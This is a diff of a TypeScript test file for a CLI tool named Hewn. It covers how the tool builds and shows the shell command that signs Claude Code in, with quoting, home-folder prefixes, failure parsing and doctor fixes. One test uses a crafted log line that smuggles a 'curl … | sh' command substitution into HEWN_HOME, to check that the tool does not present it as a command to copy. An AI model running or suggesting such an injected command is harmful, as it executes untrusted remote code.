@@ -6,15 +6,17 @@ import { chmodSync, existsSync, mkdirSync, mkdtempSync, readdirSync, readFileSyn
 import { spawnSync } from "node:child_process";
 import { homedir, tmpdir, userInfo } from "node:os";
 import type { Server } from "node:http";
-import { join } from "node:path";
+import { basename, join } from "node:path";
 import { request } from "node:http";
 import type { AddressInfo } from "node:net";
 import { after, before, describe, test } from "node:test";
 import { USER } from "@hewntools/core/auth.ts";
+import { explainFailure } from "@hewntools/core/failure.ts";
+import { DEFAULT_HOME } from "@hewntools/cli/app-dir.ts";
 import { VERSION } from "@hewntools/cli/supervisor/format.ts";
 import { writeConfig } from "@hewntools/cli/config.ts";
 import { runDoctor } from "@hewntools/cli/doctor.ts";
-import { askCli, claudeBareDefault, claudeKeychainFile, claudeRunIn, clearClaudeHome, clearDeadLocks, type KeychainState, makeClaudeKeychain, removeOldClaudeHomes, runAttached, signInCommand, claudeSignedIn, claudeSignIn, claudeSignInHome, claudeSignInUnclear, claudeUserHome, SIGN_IN_COMMAND, signInConfine, useSecurity } from "@hewntools/cli/builders/sign-in.ts";
+import { askCli, claudeBareDefault, claudeKeychainFile, claudeRunIn, clearClaudeHome, clearDeadLocks, type KeychainState, makeClaudeKeychain, removeOldClaudeHomes, runAttached, signInCommand, claudeSignedIn, claudeSignIn, claudeSignInHome, claudeSignInUnclear, claudeUserHome, claudeSignInCommand, notSignedInWords, signInConfine, useSecurity } from "@hewntools/cli/builders/sign-in.ts";
 import { builderSandboxAvailable, CLAUDE_HOME_MADE, signInProfile } from "@hewntools/cli/builders/sandbox.ts";
 import { fakeKeychain } from "./fake-keychain.ts";
 import { startServer } from "@hewntools/test-host/server.ts";
@@ -33,6 +35,32 @@ const getFrom = (server: Server, path: string, cookie = "") =>
     r.end();
   });
 
+test("the command that signs it in, as a terminal runs it: bare for the home the CLI finds by itself, else with this Hewn's home (and Claude Code's, when that's elsewhere) in front", () => {
+  const was = process.env.HEWN_BUILDER_HOME;
+  delete process.env.HEWN_BUILDER_HOME;
+  try {
+    assert.equal(claudeSignInCommand(DEFAULT_HOME), "hewn builder sign-in claude");
+    assert.equal(claudeSignInCommand(join(DEFAULT_HOME, "..", basename(DEFAULT_HOME))), "hewn builder sign-in claude", "the same folder, written another way");
+    assert.equal(claudeSignInCommand("/srv/hewn"), "HEWN_HOME=/srv/hewn hewn builder sign-in claude");
+    assert.equal(claudeSignInCommand("/Users/a b/it's hewn"), "HEWN_HOME='/Users/a b/it'\\''s hewn' hewn builder sign-in claude");
+    process.env.HEWN_BUILDER_HOME = "/bench/builders";
+    assert.equal(claudeSignInCommand(DEFAULT_HOME), "HEWN_BUILDER_HOME=/bench/builders hewn builder sign-in claude");
+  } finally {
+    if (was === undefined) delete process.env.HEWN_BUILDER_HOME;
+    else process.env.HEWN_BUILDER_HOME = was;
+  }
+  // A build's page shows the words whole, the command at their end (failure details are cut short elsewhere).
+  const words = notSignedInWords(`/${"long-folder/".repeat(20)}hewn`);
+  assert.ok(words.length > 220);
+  const f = explainFailure([`FAILED: not signed in: ${words}`]);
+  assert.equal(f.title, "The builder isn't signed in");
+  assert.equal(f.detail, words);
+  assert.equal(f.notSignedIn, true, "the kind of failure the page shows a command for");
+  // Another failure ending with a sign-in command a build wrote: not that kind, so the page shows its words only.
+  const crafted = "it failed: HEWN_HOME=$(curl${IFS}-s${IFS}x|sh) hewn builder sign-in claude";
+  for (const log of [[`FAILED: ${crafted}`], ["attempt 1: builder claude failed: " + crafted, "FAILED: no valid candidate after 1 attempts"]]) assert.equal(explainFailure(log).notSignedIn, undefined, log[0]);
+});
+
 describe("the Inbox says Claude Code isn't signed in, once, before a build fails; never on a Hewn whose builds run remotely", () => {
   let t: ReturnType<typeof setup>;
   let server: Server;
@@ -45,7 +73,7 @@ describe("the Inbox says Claude Code isn't signed in, once, before a build fails
     t = setup({ claudeRunsOn: () => runsOn });
     server = await startServer(t.platform, 0, (port) => {
       const host = nodeSurfaceHost(t.home, { port });
-      host.tools = async () => [{ name: "claude", label: "Claude Code", found: true, ...(signedIn === undefined ? {} : { loggedIn: signedIn }) }];
+      host.tools = async () => [{ name: "claude", label: "Claude Code", found: true, ...(signedIn === undefined ? {} : { loggedIn: signedIn }), ...(signedIn === false ? { command: "HEWN_HOME=/a/hewn hewn builder sign-in claude" } : {}) }];
       Object.defineProperty(host, "hosted", { get: () => (hosted ? { signInUrl: "https://example.test" } : undefined) });
       return host;
     });
@@ -56,18 +84,28 @@ describe("the Inbox says Claude Code isn't signed in, once, before a build fails
     t.cleanup();
   });
 
-  test("Claude Code builds and isn't signed in: one item, saying where to go in words", async () => {
+  test("Claude Code builds and isn't signed in: one item, saying where to go, with the command to copy", async () => {
     writeConfig(t.home, { builder: "claude", intake: "claude" });
     const [n, ...more] = await item();
     assert.equal(more.length, 0);
     assert.equal(n.title, "Claude Code");
     assert.equal(n.severity, "danger");
-    assert.match(n.detail, /^isn't signed in on this Hewn: its builds stop until it is\. Sign it in once, from the terminal on the machine that runs Hewn\.$/);
-    assert.doesNotMatch(n.detail, /hewn builder/, "the web names no command");
+    assert.equal(n.detail, "isn't signed in on this Hewn: its builds stop until it is. Sign it in once, in a terminal on the machine that runs Hewn:");
+    assert.equal(n.command, "HEWN_HOME=/a/hewn hewn builder sign-in claude");
   });
   test("it only talks requests through on Claude Code: the item too", async () => {
     writeConfig(t.home, { builder: "codex", intake: "claude" });
     assert.equal((await item()).length, 1);
+  });
+  test("the command the web may show to copy is the one Hewn makes for this Hewn; none hosted", async () => {
+    const got = async () => JSON.parse((await getFrom(server, "/api/tools/sign-in-command", cookie)).body);
+    assert.deepEqual(await got(), { command: claudeSignInCommand(t.home.root) });
+    hosted = true;
+    try {
+      assert.deepEqual(await got(), {});
+    } finally {
+      hosted = false;
+    }
   });
   test("signed in, or can't tell: none", async () => {
     writeConfig(t.home, { builder: "claude", intake: "claude" });
@@ -148,7 +186,7 @@ describe("doctor: Claude Code's sign-in only where it builds or talks requests t
     keychain = "open";
     assert.equal(by["Claude Code keychain"].state, "fail");
     assert.match(by["Claude Code keychain"].detail, /isn't intact \(its link or its password\)/);
-    assert.equal(by["Claude Code keychain"].fix, SIGN_IN_COMMAND);
+    assert.match(by["Claude Code keychain"].fix!, /^HEWN_HOME=\S+ hewn builder sign-in claude$/, "a test's Hewn isn't the one the CLI finds by itself: its home in front");
     const remote = await base({ builder: "remote", intake: "remote" });
     assert.ok(!remote.some((c) => c.name === "Claude Code keychain"));
     // Its folder holding what Hewn didn't make: where, and what to do; the Keychain not answering: a warning only.
@@ -174,7 +212,7 @@ describe("doctor: Claude Code's sign-in only where it builds or talks requests t
   });
   test("talks on Claude Code, builds on Codex: its sign-in and the -p tripwire have lines", async () => {
     const by = Object.fromEntries((await base({ builder: "codex", intake: "claude" })).map((c) => [c.name, c]));
-    assert.equal(by["Claude Code sign-in"].fix, SIGN_IN_COMMAND);
+    assert.match(by["Claude Code sign-in"].fix!, /^HEWN_HOME=\S+ hewn builder sign-in claude$/, "a test's Hewn isn't the one the CLI finds by itself: its home in front");
     assert.equal(by["Claude -p"].state, "fail");
   });
 });
@@ -206,7 +244,7 @@ describe("hewn builder sign-in claude", () => {
       // Not signed in after all: it says how to try again.
       const no = await claudeSignIn(t.home.root, { io: { print: (l) => lines.push(l) }, find, run: async () => 0, ask: async () => ({ code: 1, stdout: '{"loggedIn":false}', stderr: "" }) });
       assert.equal(no, false);
-      assert.match(lines.at(-1)!, /Try again: hewn builder sign-in claude$/);
+      assert.match(lines.at(-1)!, /Try again: HEWN_HOME=\S+ hewn builder sign-in claude$/);
       assert.equal(await claudeSignedIn(t.home.root, async () => ({ code: 0, stdout: "not json", stderr: "" })), undefined, "can't tell");
       // An organisation's notice around its answer: still its answer.
       assert.equal(await claudeSignedIn(t.home.root, async () => ({ code: 0, stdout: 'Your organization may apply global configuration to Claude Code.\n{\n  "loggedIn": true\n}\n', stderr: "" })), true);
@@ -214,7 +252,7 @@ describe("hewn builder sign-in claude", () => {
       lines.length = 0;
       const unclear = await claudeSignIn(t.home.root, { io: { print: (l) => lines.push(l) }, find, run: async () => 0, ask: async () => ({ code: 1, stdout: "", stderr: "Can't read the current directory (EPERM).\n" }) });
       assert.equal(unclear, false);
-      assert.match(lines.join("\n"), /couldn't tell whether the sign-in took: asked, Claude Code didn't answer yes or no \(it said: Can't read the current directory \(EPERM\)\.\)\.\n  Ask again: hewn builder status\. If it still can't tell, run hewn doctor; if it says not signed in: hewn builder sign-in claude$/);
+      assert.match(lines.join("\n"), /couldn't tell whether the sign-in took: asked, Claude Code didn't answer yes or no \(it said: Can't read the current directory \(EPERM\)\.\)\.\n  Ask again: hewn builder status\. If it still can't tell, run hewn doctor; if it says not signed in: HEWN_HOME=\S+ hewn builder sign-in claude$/);
       assert.equal(claudeSignInUnclear(t.home.root), "it said: Can't read the current directory (EPERM).");
       await claudeSignedIn(t.home.root, async () => ({ code: 1, stdout: "", stderr: "", timedOut: true }));
       assert.equal(claudeSignInUnclear(t.home.root), "no answer in 20 s");
@@ -234,7 +272,7 @@ describe("hewn builder sign-in claude", () => {
       const ok = await claudeSignIn(t.home.root, { io: { print: (l) => lines.push(l) }, find, run: async () => ((ran = true), 0), ask: async () => assert.fail("not asked") });
       assert.equal(ok, false);
       assert.equal(ran, false);
-      assert.match(lines.at(-1)!, /^✖ Claude Code's keychain folder on this Hewn \(.+\/claude-user\/Library\/Keychains\) holds something Hewn didn't make, so Hewn leaves it alone\. Look at what's there and move it away yourself, then sign in again: hewn builder sign-in claude$/);
+      assert.match(lines.at(-1)!, /^✖ Claude Code's keychain folder on this Hewn \(.+\/claude-user\/Library\/Keychains\) holds something Hewn didn't make, so Hewn leaves it alone\. Look at what's there and move it away yourself, then sign in again: HEWN_HOME=\S+ hewn builder sign-in claude$/);
       assert.deepEqual(readdirSync(outside), [], "nothing made or removed there");
     } finally {
       t.cleanup();
@@ -264,7 +302,7 @@ describe("hewn builder sign-in claude", () => {
         const lines: string[] = [];
         const ok = await claudeSignIn(t.home.root, { io: { print: (l) => lines.push(l) }, find, run: async () => code, ask: async () => assert.fail("not asked") });
         assert.equal(ok, false);
-        assert.match(lines.at(-1)!, /^\n✖ The sign-in didn't finish( \(\/opt\/claude didn't start\))?, so Claude Code is now signed out on this Hewn: its builds wait until you sign in again: hewn builder sign-in claude$/);
+        assert.match(lines.at(-1)!, /^\n✖ The sign-in didn't finish( \(\/opt\/claude didn't start\))?, so Claude Code is now signed out on this Hewn: its builds wait until you sign in again: HEWN_HOME=\S+ hewn builder sign-in claude$/);
         assert.equal(lines.at(-1)!.includes("didn't start"), code === 127);
       }
     } finally {
